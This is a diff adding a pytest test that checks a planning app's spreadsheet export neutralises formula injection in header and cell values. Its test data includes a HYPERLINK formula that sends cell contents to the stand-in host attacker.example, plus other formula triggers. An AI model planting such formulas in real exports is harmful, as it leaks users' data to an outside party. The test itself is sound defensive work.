@@ -290,3 +290,28 @@ def test_memberships_are_only_rewritten_when_roles_change(env):
     v5 = tok(sub, ["capacity.viewer@Retail", "capacity.admin@Retail"])
     roles = {(r["business_area"], r["role"]) for r in c.get("/api/user", headers=v5).json()["roles"]}
     assert roles == {("Retail", "capacity.admin")}
+
+
+# ---------------------------------------------------------------------------- RA-1: export header cells are not formulas
+
+def test_export_neutralises_formula_headers(env):
+    from openpyxl import load_workbook
+
+    c = env.c
+    pid = new_plan(c, ALICE, name="RA-1 plan").json()["id"]
+    payload = '=HYPERLINK("https://attacker.example/x?d="&B2&C2,"Open roster")'
+    emp = [{"BRID": "B1", "Role": "Agent", payload: "x"}, {"BRID": "B2", "Role": "Agent", " =1+1": "late column"}]
+    assert c.post("/api/planning/plan/table", headers=ALICE, json={"plan_id": pid, "name": "emp", "rows": emp}).status_code == 200
+    assert c.post("/api/planning/plan/table", headers=ALICE, json={"plan_id": pid, "name": "notes",
+                                                                   "rows": [{"@SUM(A1)": "n", "text": "+cmd"}]}).status_code == 200
+    for who in (ALICE, BOB):
+        wb = load_workbook(io.BytesIO(c.post("/api/planning/plan/export", headers=who, json={"plan_id": pid}).content))
+        for name in ("EMP", "NOTES"):
+            ws = wb[name]
+            for cell in ws[1]:
+                assert cell.data_type == "s", (name, cell.value)
+            for row in ws.iter_rows():
+                for cell in row:
+                    assert cell.data_type != "f", (name, cell.value)
+        heads = [cell.value for cell in wb["EMP"][1]]
+        assert "'" + payload in heads and "' =1+1" in heads           # every row's columns, neutralised
